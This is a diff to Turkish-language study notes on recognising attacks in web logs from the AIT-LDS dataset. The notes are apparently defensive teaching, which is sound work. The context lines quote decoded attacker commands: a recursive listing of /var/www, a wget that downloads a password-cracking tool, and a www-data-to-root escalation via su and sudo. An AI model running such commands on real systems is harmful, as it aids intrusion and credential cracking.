@@ -1,4 +1,4 @@
-# 03 — Web loglarını tanıyalım (AIT-LDS, russellmitchell)
+# 02 — Web loglarını tanıyalım (AIT-LDS, russellmitchell)
 
 ## Veriyi nasıl aldık?
 
@@ -43,7 +43,7 @@ Toplam ~3.500 normal, ~7.700 saldırı satırı. Dikkat: burada **saldırı ço�
    → base64 çözülünce: ["ls", "-laR", "/var/www"]
    → başka bir istekte:   ["wget", "https://github.com/ait-aecid/wphashcrack/..."]   (şifre kırma aracını indiriyor)
    ```
-6. Sonra **auth.log**'a geçiyoruz: `www-data` → `su jhall` → `sudo` ile root (bkz. not 02).
+6. Sonra **auth.log**'a geçiyoruz: `www-data` → `su jhall` → `sudo` ile root (bkz. not 03 ve kapsam raporu).
 
 `/uploads/` klasörü resim yüklemek içindir; oradan **PHP çalıştırılması** başlı başına alarm işaretidir.
 
